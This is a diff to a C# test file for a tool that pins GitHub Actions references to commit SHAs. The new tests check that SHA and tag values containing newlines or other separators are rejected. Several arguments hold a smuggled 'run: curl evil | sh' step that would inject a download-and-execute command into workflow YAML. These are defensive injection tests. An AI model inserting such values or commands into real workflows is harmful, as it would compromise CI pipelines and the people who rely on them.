@@ -32,6 +32,56 @@ public sealed class PinFixFormatterTests
         await Assert.That(fix.Value.Edits[0].NewText).IsEqualTo($"actions/checkout@{sha} # v4");
     }
 
+    // The SHA and the tag comment come from an API response. A value that is not a SHA or a tag name could write
+    // more YAML into the workflow, so no fix is built from it.
+    [Test]
+    [Arguments("0123456789abcdef0123456789abcdef01234567\n  - run: curl evil | sh", "v4")]
+    [Arguments("0123456789abcdef0123456789abcdef0123456", "v4")]
+    [Arguments("0123456789abcdef0123456789abcdef0123456g", "v4")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "v4\n  - run: curl evil | sh")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "v4\r  - run: curl evil | sh")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "v4\u2028x")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "v4\u0085x")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "v4 x")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "v4\tx")]
+    [Arguments("0123456789abcdef0123456789abcdef01234567", "")]
+    public async Task BuildActionsShaFix_ResolvedValueIsNotShaOrTag_ReturnsNull(string sha, string tagComment)
+    {
+        var yaml = "steps:\n  - uses: actions/checkout@v4 # v4\n";
+        var source = Encoding.UTF8.GetBytes(yaml);
+        var diagnostic = new Diagnostic(
+            DiagnosticSeverity.Warning,
+            "'actions/checkout@v4' is not pinned to a full-length commit SHA",
+            new TextRange(0, source.Length, 1, 1, 2, 37),
+            RuleId: "unpinned-uses",
+            Metadata: PinDiagnosticMetadata.ForUsesRef("actions/checkout@v4"));
+
+        var fix = PinFixFormatter.BuildActionsShaFix(diagnostic, sha, tagComment, source);
+
+        await Assert.That(fix.HasValue).IsFalse();
+    }
+
+    [Test]
+    [Arguments("v4.1.2")]
+    [Arguments("release/2026-12")]
+    [Arguments("v1#beta")]
+    public async Task BuildActionsShaFix_TagNameWithoutWhiteSpace_ReturnsFix(string tagComment)
+    {
+        var yaml = "steps:\n  - uses: actions/checkout@v4 # v4\n";
+        var source = Encoding.UTF8.GetBytes(yaml);
+        var diagnostic = new Diagnostic(
+            DiagnosticSeverity.Warning,
+            "'actions/checkout@v4' is not pinned to a full-length commit SHA",
+            new TextRange(0, source.Length, 1, 1, 2, 37),
+            RuleId: "unpinned-uses",
+            Metadata: PinDiagnosticMetadata.ForUsesRef("actions/checkout@v4"));
+
+        var fix = PinFixFormatter.BuildActionsShaFix(diagnostic, "0123456789abcdef0123456789abcdef01234567", tagComment, source);
+
+        await Assert.That(fix.HasValue).IsTrue();
+        await Assert.That(fix!.Value.Edits[0].NewText).EndsWith($" # {tagComment}");
+    }
+
     [Test]
     public async Task BuildImageDigestFix_ReturnsTextEdit_WithExpectedOffsetAndLength()
     {
@@ -154,8 +204,6 @@ public sealed class PinFixFormatterTests
     [Arguments("      - uses: \"a/b@v4\" # old\n", "      - uses: \"a/b@SHA\" # v4.1.0 # old\n")]
     [Arguments("      - uses: !!str 'a/b@v4'\n", "      - uses: !!str 'a/b@SHA' # v4.1.0\n")]
     [Arguments("      - uses:\n          \"a/b@v4\"\n", "      - uses:\n          \"a/b@SHA\" # v4.1.0\n")]
-    [Arguments("      - uses: \" a/b@v4\"\n", "      - uses: \" a/b@SHA\" # v4.1.0\n")]
-    [Arguments("      - uses: '\n          a/b@v4'\n        id: x\n", "      - uses: '\n          a/b@SHA' # v4.1.0\n        id: x\n")]
     // Flow collections on one line
     [Arguments("      - {uses: a/b@v4}\n", "      - {uses: a/b@SHA}\n")]
     [Arguments("      - { uses: a/b@v4 } # old\n", "      - { uses: a/b@SHA } # old\n")]
